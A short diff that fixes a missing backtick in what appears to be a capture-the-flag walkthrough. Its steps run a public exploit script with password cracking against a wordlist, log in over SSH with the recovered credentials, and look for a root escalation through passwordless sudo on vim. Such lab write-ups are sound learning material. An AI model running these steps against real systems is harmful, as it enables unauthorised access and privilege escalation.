@@ -16,7 +16,7 @@
 
 7. run payload : ` python2 46635.py -u http://<ip>/simple --crack -w /usr/share/wordlists/rockyou.txt `
   found - user:mitch, pass:secret 
-8. ssh : `ssh mitch@<ip> -p 2222
+8. ssh : `ssh mitch@<ip> -p 2222`
   found: user flag
 9.privilege esclate : try `sudo -l`
   found hint: no password use : /bin/sh/vim
